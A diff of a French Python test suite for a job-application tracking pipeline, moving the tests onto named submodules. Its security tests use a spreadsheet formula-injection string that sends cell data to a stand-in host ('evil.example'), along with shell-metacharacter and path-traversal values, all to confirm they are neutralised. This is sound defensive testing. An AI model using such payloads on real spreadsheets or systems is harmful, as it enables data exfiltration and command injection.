@@ -11,6 +11,7 @@ import os
 import shutil
 import sys
 import tempfile
+import types
 import unittest
 from pathlib import Path
 
@@ -30,40 +31,21 @@ sys.path.insert(0, os.path.join(PIPE, 'scripts'))
 import db  # noqa: E402
 
 
-class Facade:
-    """pipeline.py et son paquet emploi/ vus comme un seul module : lecture dans le premier module qui a le nom,
-    écriture (chemins, fonctions remplacées) dans le module qui le définit, ou dans commun pour un nom nouveau."""
-
-    def __init__(self, cli, mods):
-        object.__setattr__(self, '_mods', (cli, *mods))
-
-    def __getattr__(self, nom):
-        for m in self._mods:
-            if nom in vars(m):
-                return vars(m)[nom]
-        raise AttributeError(nom)
-
-    def __setattr__(self, nom, val):
-        cible = next((m for m in self._mods[1:] if nom in vars(m)), None)
-        if cible is None:
-            object.__setattr__(self, nom, val)
-        else:
-            setattr(cible, nom, val)
-
-
 def load_module(tmp):
+    """Charge pipeline.py et un paquet emploi/ neuf ; renvoie ses modules par nom (m.cli, m.commun, m.edition…).
+    Un test remplace un nom dans le module qui le définit (m.commun._yaml = …) : c'est là que les autres le lisent."""
     for k in [k for k in sys.modules if k == 'emploi' or k.startswith('emploi.')]:
         del sys.modules[k]  # paquet neuf à chaque test : aucun remplacement ne fuit d'un test à l'autre
     spec = importlib.util.spec_from_file_location('pipeline_t', os.path.join(PIPE, 'scripts', 'pipeline.py'))
     cli = importlib.util.module_from_spec(spec)
     spec.loader.exec_module(cli)
-    m = Facade(cli, sys.modules['emploi'].MODULES)
-    m.PIPE = tmp
-    m.DB = os.path.join(tmp, 'pipeline.db')
-    m.STATE = os.path.join(tmp, 'state.json')
-    m.ARCHIVE = os.path.join(tmp, 'state_archive.json')
-    m.BASES = os.path.join(tmp, 'state_base.json')
-    m.TRACKER = os.path.join(tmp, 'tracker.xlsx')
+    m = types.SimpleNamespace(cli=cli, **{x.__name__.split('.')[-1]: x for x in sys.modules['emploi'].MODULES})
+    m.commun.PIPE = tmp
+    m.commun.DB = os.path.join(tmp, 'pipeline.db')
+    m.commun.STATE = os.path.join(tmp, 'state.json')
+    m.commun.ARCHIVE = os.path.join(tmp, 'state_archive.json')
+    m.commun.BASES = os.path.join(tmp, 'state_base.json')
+    m.commun.TRACKER = os.path.join(tmp, 'tracker.xlsx')
     return m
 
 
@@ -260,63 +242,63 @@ class PipelineTest(unittest.TestCase):
         st = sample()
         active = {k: v for k, v in st['offers'].items() if v['stage'] not in ('Refus', 'Écartée')}
         archive = {k: v for k, v in st['offers'].items() if k not in active}
-        with open(self.m.STATE, 'w', encoding='utf-8') as f:
+        with open(self.m.commun.STATE, 'w', encoding='utf-8') as f:
             json.dump({**{k: v for k, v in st.items() if k != 'offers'}, 'offers': active}, f)
-        with open(self.m.ARCHIVE, 'w', encoding='utf-8') as f:
+        with open(self.m.commun.ARCHIVE, 'w', encoding='utf-8') as f:
             json.dump(archive, f)
-        with open(self.m.BASES, 'w', encoding='utf-8') as f:
+        with open(self.m.commun.BASES, 'w', encoding='utf-8') as f:
             json.dump({'1': {'no': 1}}, f)
-        r = quiet(self.m.migrate)
+        r = quiet(self.m.etat.migrate)
         self.assertEqual(r['migre'], 4)
-        self.assertFalse(os.path.exists(self.m.ARCHIVE))
-        self.assertFalse(os.path.exists(self.m.BASES))
-        got = self.m.load_state()['offers']
+        self.assertFalse(os.path.exists(self.m.commun.ARCHIVE))
+        self.assertFalse(os.path.exists(self.m.commun.BASES))
+        got = self.m.commun.load_state()['offers']
         self.assertEqual(set(got), {'1', '2', '3', '4'})
         self.assertNotIn('base', got['1'])
-        mirror = lire_json(self.m.STATE)
+        mirror = lire_json(self.m.commun.STATE)
         self.assertEqual(set(mirror['offers']), {'2', '3', '4'})  # miroir : offres actives seulement
         self.assertEqual(mirror['archived_counts'], {'Refus': 1})
         self.assertTrue(any(f.startswith('pipeline_') for f in os.listdir(os.path.join(self.tmp, 'backups'))))
 
     def test_set_et_show(self):
-        self.m.save_state(sample())
-        quiet(self.m.set_fields, '2', ['next_action=Relancer X'])
-        self.assertEqual(self.m.load_state()['offers']['2']['next_action'], 'Relancer X')
+        self.m.commun.save_state(sample())
+        quiet(self.m.edition.set_fields, '2', ['next_action=Relancer X'])
+        self.assertEqual(self.m.commun.load_state()['offers']['2']['next_action'], 'Relancer X')
 
     def test_offre_retablie_revient_dans_le_tracker(self):
         st = sample()
         st['offers']['4'].update({'stage': 'Écartée', 'status': 'Discarded', 'no_tracker': True})
-        self.m.save_state(st)
-        quiet(self.m.set_fields, '4', ['next_action=x'])  # toujours écartée : reste hors tracker
-        self.assertTrue(self.m.load_state()['offers']['4'].get('no_tracker'))
-        quiet(self.m.set_fields, '4', ['stage="Entretien"', 'status="Interview"'])
-        self.assertFalse(self.m.load_state()['offers']['4'].get('no_tracker'))
+        self.m.commun.save_state(st)
+        quiet(self.m.edition.set_fields, '4', ['next_action=x'])  # toujours écartée : reste hors tracker
+        self.assertTrue(self.m.commun.load_state()['offers']['4'].get('no_tracker'))
+        quiet(self.m.edition.set_fields, '4', ['stage="Entretien"', 'status="Interview"'])
+        self.assertFalse(self.m.commun.load_state()['offers']['4'].get('no_tracker'))
 
     def test_find(self):
         st = sample()
         st['offers']['3']['company'] = 'Société Zéphyr'
         st['offers']['3']['contacts_text'] = 'Alex Martin – Recruiter'
-        self.m.save_state(st)
-        r = quiet(self.m.find, ['zephyr'])
+        self.m.commun.save_state(st)
+        r = quiet(self.m.edition.find, ['zephyr'])
         self.assertEqual([x['id'] for x in r], ['3'])
         self.assertEqual(r[0]['stage'], 'Évalué')
-        self.assertEqual([x['id'] for x in quiet(self.m.find, ['societe', 'MARTIN'])], ['3'])  # sans accents, tous les termes
-        self.assertEqual([x['id'] for x in quiet(self.m.find, ['2'])], ['2'])  # id exact
-        self.assertEqual(quiet(self.m.find, ['inconnu']), [])
+        self.assertEqual([x['id'] for x in quiet(self.m.edition.find, ['societe', 'MARTIN'])], ['3'])  # sans accents, tous les termes
+        self.assertEqual([x['id'] for x in quiet(self.m.edition.find, ['2'])], ['2'])  # id exact
+        self.assertEqual(quiet(self.m.edition.find, ['inconnu']), [])
 
     def test_entretiens_pour_cette_semaine(self):
         st = sample()
-        t = self.m.today()
+        t = self.m.commun.today()
         st['offers']['2']['interviews'] = [
-            {'at': (t + self.m.timedelta(days=2)).isoformat() + 'T18:00', 'with': 'X', 'statut': 'prévu'},
-            {'at': (t - self.m.timedelta(days=3)).isoformat() + 'T10:00', 'with': 'Y'},
-            {'at': (t - self.m.timedelta(days=40)).isoformat() + 'T10:00', 'with': 'Z', 'statut': 'fait'}]
-        self.m.CANDIDATURES = os.path.join(self.tmp, 'Candidatures')
-        os.makedirs(os.path.join(self.m.CANDIDATURES, 'B_Corp'))
+            {'at': (t + self.m.commun.timedelta(days=2)).isoformat() + 'T18:00', 'with': 'X', 'statut': 'prévu'},
+            {'at': (t - self.m.commun.timedelta(days=3)).isoformat() + 'T10:00', 'with': 'Y'},
+            {'at': (t - self.m.commun.timedelta(days=40)).isoformat() + 'T10:00', 'with': 'Z', 'statut': 'fait'}]
+        self.m.commun.CANDIDATURES = os.path.join(self.tmp, 'Candidatures')
+        os.makedirs(os.path.join(self.m.commun.CANDIDATURES, 'B_Corp'))
         for n in ('Carte mentale B.html', 'Carte mentale B.pdf', 'Réponses entretien B.docx', 'CV.pdf'):
-            open(os.path.join(self.m.CANDIDATURES, 'B_Corp', n), 'w').close()
+            open(os.path.join(self.m.commun.CANDIDATURES, 'B_Corp', n), 'w').close()
         st['offers']['2']['folder'] = 'Candidatures/B_Corp/'
-        rows = self.m.entretiens_rows(st)
+        rows = self.m.tableau.entretiens_rows(st)
         self.assertEqual([r['avec'] for r in rows], ['Y', 'X'])  # 40 jours : hors fenêtre ; ordre chronologique
         self.assertTrue(rows[0]['a_debriefer'])
         self.assertFalse(rows[1]['a_debriefer'])
@@ -328,50 +310,50 @@ class PipelineTest(unittest.TestCase):
         st['offers']['3']['stage'] = 'Inconnue'
         st['offers']['4']['no'] = 1  # numéro déjà porté par l'offre 1
         st['offers']['2']['interviews'][0]['at'] = 'mardi'
-        self.m.save_state(st)
-        r = quiet(self.m.check_data)
+        self.m.commun.save_state(st)
+        r = quiet(self.m.etat.check_data)
         self.assertFalse(r['ok'])
         txt = ' | '.join(r['problemes'])
         for attendu in ('étape inconnue', 'numéro de tracker 1', 'entretien sans date'):
             self.assertIn(attendu, txt)
-        self.m.save_state(sample())
-        self.assertTrue(quiet(self.m.check_data)['ok'])
+        self.m.commun.save_state(sample())
+        self.assertTrue(quiet(self.m.etat.check_data)['ok'])
 
     def test_restore(self):
-        self.m.save_state(sample())  # crée aussi la copie du jour
+        self.m.commun.save_state(sample())  # crée aussi la copie du jour
         copie = next(f for f in os.listdir(os.path.join(self.tmp, 'backups')) if f.startswith('pipeline_'))
-        quiet(self.m.set_fields, '2', ['next_action=Après la copie'])
-        liste = quiet(self.m.restore)
+        quiet(self.m.edition.set_fields, '2', ['next_action=Après la copie'])
+        liste = quiet(self.m.etat.restore)
         self.assertEqual(liste['copies'][0]['fichier'], copie)
-        r = quiet(self.m.restore, copie)
+        r = quiet(self.m.etat.restore, copie)
         self.assertEqual(r['offres'], 4)
-        self.assertNotIn('next_action', self.m.load_state()['offers']['2'])
+        self.assertNotIn('next_action', self.m.commun.load_state()['offers']['2'])
         self.assertTrue(r['ancienne_base'].startswith('pipeline_avant-restore_'))
         with self.assertRaises(SystemExit):
-            self.m.restore('absente.db')
+            self.m.etat.restore('absente.db')
 
     @unittest.skipUnless(os.path.exists(REAL_TRACKER), 'pas de tracker sur ce poste')
     def test_export_tracker(self):
         import openpyxl
-        shutil.copy2(REAL_TRACKER, self.m.TRACKER)
-        wb = openpyxl.load_workbook(self.m.TRACKER)
+        shutil.copy2(REAL_TRACKER, self.m.commun.TRACKER)
+        wb = openpyxl.load_workbook(self.m.commun.TRACKER)
         ws = wb['Opportunities']
         for r in range(4, ws.max_row + 1):  # tracker vide de lignes pour un test maîtrisé
             for c in range(1, ws.max_column + 1):
                 ws.cell(r, c).value = None
-        wb.save(self.m.TRACKER)
-        self.m.save_state(sample())
-        r1 = quiet(self.m.sync)
+        wb.save(self.m.commun.TRACKER)
+        self.m.commun.save_state(sample())
+        r1 = quiet(self.m.tracker.sync)
         self.assertEqual(r1['tracker'], 'exporte')
         self.assertEqual(r1['lignes_ajoutees'], 3)  # 1, 2 et 3 (numéro attribué) ; le prospect 4 n'entre pas
-        st = self.m.load_state()
+        st = self.m.commun.load_state()
         self.assertEqual(st['offers']['3']['no'], 3)
         self.assertNotIn('no', st['offers']['4'])
-        self.assertEqual(quiet(self.m.sync)['tracker'], 'inchange')  # rien n'a changé : Excel pas ouvert
-        quiet(self.m.set_fields, '2', ['next_action=Préparer le cas R&D'])
-        r3 = quiet(self.m.sync)
+        self.assertEqual(quiet(self.m.tracker.sync)['tracker'], 'inchange')  # rien n'a changé : Excel pas ouvert
+        quiet(self.m.edition.set_fields, '2', ['next_action=Préparer le cas R&D'])
+        r3 = quiet(self.m.tracker.sync)
         self.assertEqual((r3['tracker'], r3['cellules_ecrites']), ('exporte', 1))
-        ws = openpyxl.load_workbook(self.m.TRACKER)['Opportunities']
+        ws = openpyxl.load_workbook(self.m.commun.TRACKER)['Opportunities']
         self.assertTrue(ws.protection.sheet)
         col = next(c for c in range(1, ws.max_column + 1) if ws.cell(3, c).value == 'Next action')
         row = next(r for r in range(4, ws.max_row + 1) if ws.cell(r, 1).value == 2)
@@ -384,8 +366,8 @@ class JsonTest(unittest.TestCase):
         try:
             m = load_module(tmp)
             p = os.path.join(tmp, 'x.json')
-            self.assertTrue(m._write_json(p, {'a': 'é'}))
-            self.assertFalse(m._write_json(p, {'a': 'é'}))
+            self.assertTrue(m.commun._write_json(p, {'a': 'é'}))
+            self.assertFalse(m.commun._write_json(p, {'a': 'é'}))
             with open(p, encoding='utf-8') as f:
                 self.assertEqual(f.read(), '{"a":"é"}')
         finally:
@@ -400,8 +382,8 @@ class ExportTest(unittest.TestCase):
             st = sample()
             st['progress'] = [{'at': '2026-11-30T10:00:00', 'state': 'done', 'step': '1/8 Prospection'}]
             st['offers']['5'] = {'id': '5', 'role': 'Chef de projet', 'stage': 'Prospect', 'country': 'Pays A'}
-            m.save_state(st)
-            quiet(m.export_dashboard)
+            m.commun.save_state(st)
+            quiet(m.tableau.export_dashboard)
             rows = lire_json(os.path.join(tmp, 'dashboard', 'pipeline.json'))
             r = [x for x in rows if x.get('table') == 'offre' and x.get('id') == '5']
             self.assertEqual(len(r), 1)
@@ -417,7 +399,7 @@ class PrefiltreTest(unittest.TestCase):
             m = load_module(tmp)
             rules = {'pays_exclus': ['Pays B'],
                      'pays_exclus_sauf': {'pays': ['Pays A', 'Country A'], 'mots': ['secteur x', 'domaine y']}}
-            r = m.prefilter_reason
+            r = m.prospects.prefilter_reason
             self.assertIsNone(r({'role': 'Analyste secteur X', 'country': 'Pays A'}, rules))
             self.assertIsNone(r({'role': 'Analyste', 'country': 'Country A', 'company': 'Acme Domaine Y'}, rules))
             self.assertIn('hors secteur', r({'role': 'Analyste', 'country': 'Pays A', 'company': 'Exemple SA'}, rules))
@@ -440,28 +422,28 @@ class SecuriteTest(unittest.TestCase):
     def test_formule_excel_neutralisee(self):
         from openpyxl import Workbook
         c = Workbook().active['A1']
-        self.m._set_cell(c, self.m._cell('company', '=WEBSERVICE("http://evil.example/?d="&C5)'))
+        self.m.tracker._set_cell(c, self.m.tracker._cell('company', '=WEBSERVICE("http://evil.example/?d="&C5)'))
         self.assertEqual(c.data_type, 's')
-        self.m._set_cell(c, '+33 6 00 00 00 00')
+        self.m.tracker._set_cell(c, '+33 6 00 00 00 00')
         self.assertEqual(c.data_type, 's')
 
     def test_caracteres_de_controle_retires(self):
-        self.assertEqual(self.m._cell('notes', 'abc\x0bdef\x00'), 'abc def ')
-        self.assertEqual(len(self.m._cell('notes', 'x' * 40000)), 32767)
+        self.assertEqual(self.m.tracker._cell('notes', 'abc\x0bdef\x00'), 'abc def ')
+        self.assertEqual(len(self.m.tracker._cell('notes', 'x' * 40000)), 32767)
 
     def test_set_refuse_id_et_no(self):
-        self.m.save_state(sample())
+        self.m.commun.save_state(sample())
         for p in ('id=../../Candidatures', 'no=1'):
             with self.assertRaises(SystemExit):
-                quiet(self.m.set_fields, '3', [p])
+                quiet(self.m.edition.set_fields, '3', [p])
 
     def test_candidats_sans_cles_reservees(self):
         for k in ('id', 'no', 'interviews', 'stage', 'status', 'approche_directe', 'no_tracker', 'followups'):
-            self.assertIn(k, self.m.RESERVED_KEYS)
+            self.assertIn(k, self.m.commun.RESERVED_KEYS)
 
     def test_dossier_reste_sous_candidatures(self):
         for f in ('C:/Users', 'Candidatures/../..', '../x'):
-            self.assertEqual(self.m.dossier_candidature({'folder': f, 'company': ''}), '')
+            self.assertEqual(self.m.tableau.dossier_candidature({'folder': f, 'company': ''}), '')
 
     def test_geo_injection_yaml(self):
         import geo
@@ -514,9 +496,9 @@ class SecuriteTest(unittest.TestCase):
     # ---------- revue de sécurité de la 0.9.1 ----------
     def test_ctrl_ufffe_et_demi_paires(self):
         bad = 'a' + chr(0xFFFE) + 'b' + chr(0xDC80) + 'c' + chr(0xFFFF) + 'd' + chr(0xD800)
-        self.assertEqual(self.m._cell('notes', bad), 'a b c d ')
-        self.assertEqual(self.m._cell('role', {'a': 1}), '{"a": 1}')
-        self.assertEqual(self.m._cell('role', ['x', chr(0xDC80)]), '["x", " "]')
+        self.assertEqual(self.m.tracker._cell('notes', bad), 'a b c d ')
+        self.assertEqual(self.m.tracker._cell('role', {'a': 1}), '{"a": 1}')
+        self.assertEqual(self.m.tracker._cell('role', ['x', chr(0xDC80)]), '["x", " "]')
 
     def test_tracker_ecrit_de_facon_atomique(self):
         cible = os.path.join(self.tmp, 'tracker.xlsx')
@@ -530,27 +512,27 @@ class SecuriteTest(unittest.TestCase):
                 raise ValueError('caractère refusé au milieu de l\'écriture')
 
         with self.assertRaises(ValueError):
-            self.m._save_workbook(Casse(), cible)
+            self.m.commun._save_workbook(Casse(), cible)
         with open(cible, 'rb') as f:
             self.assertEqual(f.read(), b'ORIGINAL')
         self.assertEqual(os.listdir(self.tmp), ['tracker.xlsx'])  # aucun fichier temporaire laissé
         from openpyxl import Workbook, load_workbook
         wb = Workbook()
         wb.active['A1'] = 'ok'
-        self.m._save_workbook(wb, cible)
+        self.m.commun._save_workbook(wb, cible)
         self.assertEqual(load_workbook(cible).active['A1'].value, 'ok')
-        self.m._write_text(os.path.join(self.tmp, 'x.json'), '[]')
+        self.m.commun._write_text(os.path.join(self.tmp, 'x.json'), '[]')
         self.assertEqual(sorted(os.listdir(self.tmp)), ['tracker.xlsx', 'x.json'])
 
     def test_set_from_fichier(self):
-        self.m.save_state(sample())
+        self.m.commun.save_state(sample())
         p = os.path.join(self.tmp, 'set.json')
         val = {'notes': 'a $(calc) `x` & b ' + chr(0xDC80), 'contacts_text': 'Camille DURAND', 'folder': 'Acme & Co/',
                'interviews': [{'at': '2026-12-10T10:00', 'with': 'X'}]}
         with open(p, 'w', encoding='utf-8') as f:
             json.dump(val, f)
-        quiet(self.m.main, ['set', '3', '--from', p])
-        o = self.m.load_state()['offers']['3']
+        quiet(self.m.cli.main, ['set', '3', '--from', p])
+        o = self.m.commun.load_state()['offers']['3']
         self.assertEqual(o['notes'], 'a $(calc) `x` & b ')
         self.assertEqual(o['folder'], 'Acme & Co/')
         self.assertEqual(o['interviews'][0]['with'], 'X')
@@ -559,18 +541,18 @@ class SecuriteTest(unittest.TestCase):
             with open(p, 'w', encoding='utf-8') as f:
                 json.dump(bad, f)
             with self.subTest(bad=bad), self.assertRaises(SystemExit):
-                quiet(self.m.set_from, '3', p)
+                quiet(self.m.edition.set_from, '3', p)
 
     def test_dossier_valide_par_set(self):
-        self.m.save_state(sample())
+        self.m.commun.save_state(sample())
         for bad in ('../x', 'C:/Users', 'Acme/Sous', 'a..b', '..', '.cache', 'Acme$(x)', 'Acme;rm', '/abs'):
             with self.subTest(bad=bad), self.assertRaises(SystemExit):
-                quiet(self.m.set_fields, '3', [f'folder={bad}'])
-        quiet(self.m.set_fields, '3', ["folder=Candidatures/L'Exemple-SA/"])
-        self.assertEqual(self.m.load_state()['offers']['3']['folder'], "L'Exemple-SA/")
+                quiet(self.m.edition.set_fields, '3', [f'folder={bad}'])
+        quiet(self.m.edition.set_fields, '3', ["folder=Candidatures/L'Exemple-SA/"])
+        self.assertEqual(self.m.commun.load_state()['offers']['3']['folder'], "L'Exemple-SA/")
 
     def test_check_chiffres_en_ensembles(self):
-        f = self.m.chiffres_hors_sources
+        f = self.m.controles.chiffres_hors_sources
         self.assertEqual(f('CA de 160 M€', 'CA de 60 M€'), ['160'])  # 160 n'est plus « trouvé » dans 1600 ou 60
         self.assertEqual(f('1 200 salariés, 4,5 M€', '1,200 people, 4.5 M€'), [])
         self.assertEqual(f('12 sites', '120 sites'), [])  # 12 : nombre admis (plan à 12 mois)
@@ -591,7 +573,7 @@ class SecuriteTest(unittest.TestCase):
                 with self.assertRaises(SystemExit) as cm:
                     r = io.StringIO()
                     with contextlib.redirect_stdout(r):
-                        self.m.check_doc(doc, *args)
+                        self.m.controles.check_doc(doc, *args)
                 self.assertEqual(cm.exception.code, 1)
                 out = json.loads(r.getvalue())
                 self.assertEqual(out['chiffres_hors_sources'], ['987654'])
@@ -601,20 +583,20 @@ class SecuriteTest(unittest.TestCase):
         rules = {'pays_exclus': ['USA', 'United States']}
         for c in ('USA (Texas)', 'US', 'U.S.A.', 'Texas, US', 'United States of America', 'usa'):
             with self.subTest(c=c):
-                self.assertIn('pays exclu', self.m.prefilter_reason({'role': 'Directeur', 'country': c}, rules) or '')
+                self.assertIn('pays exclu', self.m.prospects.prefilter_reason({'role': 'Directeur', 'country': c}, rules) or '')
         for c in ('France', 'Île-de-France, FR', 'Indiana', 'Australia', 'Allemagne (Bavière)', 'Russie'):
             with self.subTest(c=c):
-                self.assertIsNone(self.m.prefilter_reason({'role': 'Directeur', 'country': c}, rules))
+                self.assertIsNone(self.m.prospects.prefilter_reason({'role': 'Directeur', 'country': c}, rules))
 
     def test_add_prospects_valeurs_non_scalaires(self):
-        self.m.save_state(sample())
-        self.m.prefilter_rules = dict
+        self.m.commun.save_state(sample())
+        self.m.prospects.prefilter_rules = dict
         p = os.path.join(self.tmp, 'cands.json')
         with open(p, 'w', encoding='utf-8') as f:
             json.dump([{'company': 'Acme' + chr(0xDC80), 'role': {'a': 1}, 'location': ['Paris'], 'link': 'https://example.com/1'}], f)
-        r = quiet(self.m.add_prospects, p, False)
+        r = quiet(self.m.prospects.add_prospects, p, False)
         oid = r['added'][0]
-        o = self.m.load_state()['offers'][oid]
+        o = self.m.commun.load_state()['offers'][oid]
         self.assertEqual(o['company'], 'Acme')
         self.assertEqual(o['role'], '{"a": 1}')
         self.assertEqual(o['location'], '["Paris"]')
@@ -639,8 +621,8 @@ class ContratsTest(unittest.TestCase):
     def setUp(self):
         self.tmp = tempfile.mkdtemp()
         self.m = load_module(self.tmp)
-        self.m._yaml = lambda path=None: self.CRIT
-        self.m.save_state(sample())
+        self.m.commun._yaml = lambda path=None: self.CRIT
+        self.m.commun.save_state(sample())
         self.d = os.path.join(self.tmp, 'drafts', '3')
         os.makedirs(self.d)
 
@@ -663,51 +645,51 @@ class ContratsTest(unittest.TestCase):
                     self.ev(salaire={'publie': 'non', 'devise': 'euros', 'base': 'fixe'})):
             p = self.ecrire('evaluation.json', bad)
             with self.subTest(bad=bad), self.assertRaises(SystemExit):
-                quiet(self.m.score, '3', p)
-            self.assertEqual(self.m.load_state()['offers']['3']['score'], 80)  # inchangé
+                quiet(self.m.notation.score, '3', p)
+            self.assertEqual(self.m.commun.load_state()['offers']['3']['score'], 80)  # inchangé
 
     def test_score_accepte_un_format_valide(self):
         p = self.ecrire('evaluation.json', self.ev(salaire={'publie': False, 'min': 90, 'max': 110, 'devise': 'EUR',
                                                            'base': 'fixe brut annuel', 'confiance': 'faible', 'sources': []}))
-        self.assertEqual(quiet(self.m.score, '3', p)['score'], 83)
+        self.assertEqual(quiet(self.m.notation.score, '3', p)['score'], 83)
 
     def test_matrice_invalide_refusee_par_score(self):
         self.ecrire('matrice.json', [{'exigence': 'x', 'priorite': 'indispensable', 'couverture': 0.7}])
         with self.assertRaises(SystemExit) as e:
-            quiet(self.m.score, '3', self.ecrire('evaluation.json', self.ev()))
+            quiet(self.m.notation.score, '3', self.ecrire('evaluation.json', self.ev()))
         self.assertIn('matrice', str(e.exception))
 
     def test_validate(self):
         p = self.ecrire('evaluation.json', self.ev(criteres={'secteur': {'note': 0.7, 'preuve': 'a'}, 'adequation_parcours':
                                                            {'note': 0.5, 'preuve': 'b'}, 'inconnu': {'note': 1, 'preuve': 'c'}}))
         with self.assertRaises(SystemExit) as e:
-            quiet(self.m.validate, p)
+            quiet(self.m.contrats.validate, p)
         self.assertEqual(e.exception.code, 0)
-        err, warn = self.m.controle('evaluation', lire_json(p))
+        err, warn = self.m.contrats.controle('evaluation', lire_json(p))
         self.assertEqual(err, [])
         self.assertEqual(len(warn), 2)  # clé inconnue + note hors palier
         p = self.ecrire('_reponses_2026-12-09.json', [{'thread': 't', 'type': 'ghost'}])
         with self.assertRaises(SystemExit) as e:
-            quiet(self.m.validate, p)
+            quiet(self.m.contrats.validate, p)
         self.assertEqual(e.exception.code, 1)
 
     def test_reponses_invalides_refusees(self):
         p = self.ecrire('_reponses_2026-12-09.json', [{'thread': 't9', 'id': '2', 'company': 'B', 'type': 'invitation'}])
         with self.assertRaises(SystemExit):
-            quiet(self.m.reponses, p)
-        self.assertNotIn('t9', [r['thread'] for r in self.m.load_state().get('responses', [])])
+            quiet(self.m.gmail.reponses, p)
+        self.assertNotIn('t9', [r['thread'] for r in self.m.commun.load_state().get('responses', [])])
 
     def test_prospects_invalides_ecartes_et_signales(self):
-        self.m.prefilter_rules = dict
+        self.m.prospects.prefilter_rules = dict
         p = self.ecrire('_prospection_2026-12-09.json', [{'company': 'E', 'role': 'Directeur'}, {'company': '', 'role': 'X'}, 'texte'])
-        r = quiet(self.m.add_prospects, p, False)
+        r = quiet(self.m.prospects.add_prospects, p, False)
         self.assertEqual(len(r['added']), 1)
         self.assertEqual(len(r['format_invalide']), 2)
 
     def test_brief_evaluation(self):
-        self.m.CRIT = {**self.CRIT, 'eliminatoires': ['Visa requis'], 'prospection': {'gros': 'x' * 5000}}
-        self.m._yaml = lambda path=None: self.m.CRIT
-        b = quiet(self.m.brief, '3', 'evaluation')
+        crit = {**self.CRIT, 'eliminatoires': ['Visa requis'], 'prospection': {'gros': 'x' * 5000}}
+        self.m.commun._yaml = lambda path=None: crit
+        b = quiet(self.m.contrats.brief, '3', 'evaluation')
         self.assertEqual(b['offre']['company'], 'C')
         self.assertEqual(b['criteres']['adequation_parcours'], {'libelle': None, 'calcule_par_score': True})
         self.assertNotIn('poids', b['criteres']['secteur'])
@@ -715,28 +697,28 @@ class ContratsTest(unittest.TestCase):
         self.assertEqual(b['eliminatoires'], ['Visa requis'])
         self.assertFalse(b['offre_md_existe'])
         with self.assertRaises(SystemExit):
-            quiet(self.m.brief, '99', 'evaluation')
+            quiet(self.m.contrats.brief, '99', 'evaluation')
         with self.assertRaises(SystemExit):
-            quiet(self.m.brief, '3', 'inconnue')
+            quiet(self.m.contrats.brief, '3', 'inconnue')
 
     def test_brief_cv(self):
         with self.assertRaises(SystemExit):                    # pas encore de matrice
-            quiet(self.m.brief, '3', 'cv')
+            quiet(self.m.contrats.brief, '3', 'cv')
         self.ecrire('matrice.json', [
             {'exigence': 'A', 'citation': 'a', 'priorite': 'must', 'preuve': 'p', 'couverture': 1, 'mot_cle_ATS': 'a'},
             {'exigence': 'B', 'citation': 'b', 'priorite': 'nice', 'preuve': '', 'couverture': 0.5, 'mot_cle_ATS': 'b'}])
-        b = quiet(self.m.brief, '3', 'cv')
+        b = quiet(self.m.contrats.brief, '3', 'cv')
         self.assertEqual(b['must_resume'], ['A'])
         self.assertEqual(b['ecarts_story_bank'], ['B'])
         self.assertNotIn('citation', b['exigences'][0])
 
     def test_tics_de_candidature(self):
-        self.m._BASE = 'proven track record in turnarounds'   # CV de base validé
+        self.m.controles._BASE = 'proven track record in turnarounds'   # CV de base validé
         lettre = ('Fort de mon expérience, je me permets de vous écrire. Résultat ? Une marge doublée.\n'
                   'Ce n’est pas une question de moyens, c’est une question de méthode, et je reste à votre disposition.\n'
                   'Days 1–30 – Understand: meet the engineers, project leads and key clients, review the pipeline and margins.\n'
                   'In my last role I led the turnaround — margins up — and a proven track record of growth across three countries.')
-        lex, st, tirets, admis = self.m.tics(lettre)
+        lex, st, tirets, admis = self.m.controles.tics(lettre)
         self.assertIn('Fort de mon', lex)
         self.assertTrue(any(x.lower().startswith('je me permets') for x in lex))
         self.assertTrue(any('disposition' in x for x in lex))
@@ -744,28 +726,28 @@ class ContratsTest(unittest.TestCase):
         self.assertEqual({s.split(' :')[0] for s in st}, {'pont de révélation', 'parallélisme négatif'})
         self.assertEqual(tirets, 2)                                   # le tiret d'étiquette « Days 1–30 – » ne compte pas
         propre = 'J’ai dirigé 450 personnes sur 12 sites.\nObjet : Candidature – Responsable Achats – Paris'
-        self.assertEqual(self.m.tics(propre)[:3], ([], [], 0))
+        self.assertEqual(self.m.controles.tics(propre)[:3], ([], [], 0))
 
     def test_conflit_d_ecriture_message_clair(self):
         def concurrent():
-            st = self.m.load_state()
-            autre = self.m.load_state()
+            st = self.m.commun.load_state()
+            autre = self.m.commun.load_state()
             autre['offers']['3']['notes'] = 'autre processus'
-            self.m.save_state(autre)
+            self.m.commun.save_state(autre)
             st['offers']['3']['notes'] = 'moi'
-            self.m.save_state(st)
-        self.m.find = lambda terms: concurrent()
+            self.m.commun.save_state(st)
+        self.m.edition.find = lambda terms: concurrent()
         with self.assertRaises(SystemExit) as e:
-            self.m.main(['find', 'x'])
+            self.m.cli.main(['find', 'x'])
         r = json.loads(e.exception.code)
         self.assertIs(r['ok'], False)
         self.assertIn('Conflit', r['erreur'])
-        self.assertEqual(self.m.load_state()['offers']['3']['notes'], 'autre processus')
+        self.assertEqual(self.m.commun.load_state()['offers']['3']['notes'], 'autre processus')
 
     def erreur_cli(self, *argv):
         """Lance la ligne de commande ; renvoie le message de l'erreur JSON uniforme (code de sortie non nul)."""
         with self.assertRaises(SystemExit) as e:
-            self.m.main(list(argv))
+            self.m.cli.main(list(argv))
         r = json.loads(e.exception.code)  # une seule ligne JSON, jamais une trace
         self.assertEqual(set(r), {'ok', 'erreur'})
         self.assertIs(r['ok'], False)
@@ -781,18 +763,18 @@ class ContratsTest(unittest.TestCase):
         self.assertIn('etape', self.erreur_cli('brief', '3', 'lettre'))
         self.assertIn('required', self.erreur_cli('score', '3'))                 # argument manquant
         self.assertIn('Fichier', self.erreur_cli('score', '3', os.path.join(self.d, 'absent.json')).capitalize())
-        self.assertEqual(self.m.load_state()['offers']['3'].get('score'), sample()['offers']['3'].get('score'))  # rien d'écrit
+        self.assertEqual(self.m.commun.load_state()['offers']['3'].get('score'), sample()['offers']['3'].get('score'))  # rien d'écrit
 
     def test_cli_succes_et_aide(self):
         for argv, attendu in ((['show', '3'], '"id":"3"'), ([], 'Usage'), (['aide'], 'Usage')):
             out = io.StringIO()
             with contextlib.redirect_stdout(out):
-                self.m.main(argv)
+                self.m.cli.main(argv)
             self.assertIn(attendu, out.getvalue())
         out = io.StringIO()
         with contextlib.redirect_stdout(out):
-            self.m.main(['set', '3', 'notes=via cli'])
-        self.assertEqual(self.m.load_state()['offers']['3']['notes'], 'via cli')
+            self.m.cli.main(['set', '3', 'notes=via cli'])
